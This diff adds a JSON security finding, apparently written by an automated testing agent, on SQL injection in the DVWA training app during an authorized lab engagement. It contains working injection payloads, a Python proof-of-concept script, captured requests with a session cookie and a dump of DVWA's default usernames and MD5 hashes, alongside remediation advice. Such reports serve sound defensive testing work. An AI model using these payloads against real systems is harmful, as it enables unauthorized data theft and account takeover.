@@ -1,0 +1,43 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-12 00:55:06 UTC",
+    "description": "The `id` parameter of the DVWA \"SQL Injection\" page (`GET /vulnerabilities/sqli/`) is concatenated directly into a SQL query without sanitization or parameterization, allowing an authenticated user to alter query logic and extract the entire `users` table, including usernames and password hashes.",
+    "impact": "An authenticated attacker can read every row of the `users` table — all usernames and their MD5 password hashes (admin/5f4dcc3b5aa765d61d8327deb882cf99, gordonb/e99a18c428cb38d5f260853678922e03, 1337/8d3533d75ae2c3966d7e0d4fcc69216b, pablo/0d107d09f5bbe40cade3de5c71e9e9b7, smithy/5f4dcc3b5aa765d61d8327deb882cf99). The hashes are unsalted MD5 and crack trivially offline, enabling full account takeover of every application user. The injection primitive also permits arbitrary predicate manipulation and could be extended to schema enumeration or, depending on DB grants, write operations.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "The DVWA SQL Injection page at security level Low takes the user-supplied `id` GET parameter and inserts it directly into a SQL query via string concatenation, of the form `SELECT first_name, last_name FROM users WHERE user_id = '$id';`. Because the value is never cast to an integer, escaped, or bound as a parameter, the single quote in the payload terminates the string literal and the remainder of the input is interpreted as SQL. Two payloads demonstrate this end to end: (1) `1' OR '1'='1` closes the literal and appends a tautological OR predicate, so the WHERE clause matches every row and the response renders all five users (admin, Gordon Brown, Hack Me, Pablo Picasso, Bob Smith); (2) `1' UNION SELECT user,password FROM users#` closes the literal, unions in an attacker-chosen column pair (username and password hash), and comments out the trailing quote with `#`, causing the response to render the complete `users` table — usernames in the \"First name\" position and MD5 password hashes in the \"Surname\" position. The server (nginx/1.30.6) returned HTTP 200 with the injected result set inline in the `vulnerable_code_area` div, confirming the injected SQL executed rather than being treated as data. No prepared statements, input validation, or WAF filtering were observed on this path.",
+    "poc_description": "1. Log in to DVWA at http://host.docker.internal:4280/login.php with username `admin` and password `password`, and confirm the security level is Low on the DVWA Security page.\n2. Capture the session cookies (`PHPSESSID` and `security=low`) from the authenticated browser session.\n3. Send `GET /vulnerabilities/sqli/?id=1&Submit=Submit` with the session cookies to observe the baseline behavior: a single row (ID: 1, First name: admin, Surname: admin).\n4. Send `GET /vulnerabilities/sqli/?id=1%27%20OR%20%271%27%3D%271&Submit=Submit` — the tautology makes the WHERE clause true and all 5 user rows are returned.\n5. Send `GET /vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%20user,password%20FROM%20users%23&Submit=Submit` — the response renders every username alongside its password hash, confirming arbitrary extraction from the `users` table.",
+    "poc_script_code": "```python\nimport re\nimport requests\n\nBASE = \"http://host.docker.internal:4280\"\nCOOKIES = {\"PHPSESSID\": \"c106de7803d786923f06760108699fb0\", \"security\": \"low\"}\n\npayloads = [\n    (\"baseline\", \"1\"),\n    (\"tautology\", \"1' OR '1'='1\"),\n    (\"union_dump\", \"1' UNION SELECT user,password FROM users#\"),\n]\n\nfor name, payload in payloads:\n    response = requests.get(\n        BASE + \"/vulnerabilities/sqli/\",\n        params={\"id\": payload, \"Submit\": \"Submit\"},\n        cookies=COOKIES,\n        timeout=20,\n    )\n    match = re.search(r'<div class=\"vulnerable_code_area\">(.*?)</div>', response.text, re.S)\n    results = re.sub(r\"</?[^>]+>\", \"\", match.group(1)).strip() if match else \"(no results)\"\n    print(f\"[{name}] payload: {payload!r} -> HTTP {response.status_code}\")\n    print(results)\n```",
+    "remediation_steps": "Replace the string-concatenated query with a prepared statement using bound parameters — for example MySQLi's `prepare()`/`bind_param()` or PDO with named placeholders — so the `id` value is never interpolated into SQL text. Additionally, validate that `id` is an integer before use (e.g. `intval()` / `ctype_digit()`), run the application's database account with least privilege (no FILE or DDL grants), and store passwords with a modern adaptive hash (bcrypt/Argon2) rather than unsalted MD5. Note that upstream DVWA's \"Impossible\" level implements the parameterized version of this query and can be used as the reference fix.",
+    "evidence": "Exact payload submitted (URL-decoded request line captured by the proxy):\n\n```http\nGET /vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2Cpassword+FROM+users%23&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\nCookie: PHPSESSID=c106de7803d786923f06760108699fb0; security=low\n```\n\nPayload as submitted to the `id` parameter: `1' UNION SELECT user,password FROM users#`\n\nRaw HTTP response body (HTTP 200, `vulnerable_code_area` div, tags shown as rendered) — full `users` table dump with usernames in \"First name\" and MD5 password hashes in \"Surname\":\n\n```html\n<pre>ID: 1' UNION SELECT user,password FROM users#<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: 1' UNION SELECT user,password FROM users#<br />First name: admin<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n<pre>ID: 1' UNION SELECT user,password FROM users#<br />First name: gordonb<br />Surname: e99a18c428cb38d5f260853678922e03</pre>\n<pre>ID: 1' UNION SELECT user,password FROM users#<br />First name: 1337<br />Surname: 8d3533d75ae2c3966d7e0d4fcc69216b</pre>\n<pre>ID: 1' UNION SELECT user,password FROM users#<br />First name: pablo<br />Surname: 0d107d09f5bbe40cade3de5c71e9e9b7</pre>\n<pre>ID: 1' UNION SELECT user,password FROM users#<br />First name: smithy<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n```\n\nCorroborating tautology payload `1' OR '1'='1` (proxy request 69) returned all 5 user rows (admin, Gordon Brown, Hack Me, Pablo Picasso, Bob Smith), versus the baseline `id=1` (proxy request 68) which returned only the single admin row — proving the predicate is attacker-controlled.",
+    "assumptions": "Assumes an authenticated DVWA session (any valid account, e.g. admin/password as provided for this authorized lab engagement) and DVWA security level set to Low.",
+    "counterevidence": "Actively looked for mitigations: no input sanitization or parameterization exists on this path — the `id` parameter is concatenated directly into the SQL string (confirmed by the injected SQL syntax being executed verbatim, returning all rows). No WAF or query filtering was observed (payloads with quotes, UNION SELECT, and # comments passed through and executed). Authentication (PHPSESSID) is required to reach the page, which is the only constraint found; it does not prevent exploitation since any authenticated low-privilege user reaches the endpoint. The security level was set to Low per engagement instructions; at higher DVWA levels the page applies checks that would mitigate this specific payload, but the tested configuration (Low) is the configured state of the target.",
+    "confidence": "high",
+    "severity_change_conditions": "If the application's database account were confirmed to have write privileges (FILE, UPDATE on auth tables) or the endpoint were reachable without authentication, the severity would rise to critical; conversely, upgrading the DVWA security level (which parameterizes the query) eliminates this specific issue.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "68",
+      "69",
+      "70"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "68eed42d",
+    "agent_name": "DVWA SQLi Specialist"
+  }
+]
